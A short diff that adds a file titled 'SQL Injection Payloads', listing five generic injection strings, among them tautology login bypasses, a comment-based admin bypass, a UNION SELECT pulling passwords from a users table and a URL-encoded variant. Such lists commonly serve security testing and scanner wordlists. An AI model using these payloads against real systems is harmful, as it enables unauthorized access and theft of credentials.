@@ -1,0 +1,7 @@
+# SQL Injection Payloads
+
+' OR '1'='1
+admin' --
+' UNION SELECT password FROM users --
+" OR "1"="1
+%25' OR '1'='1
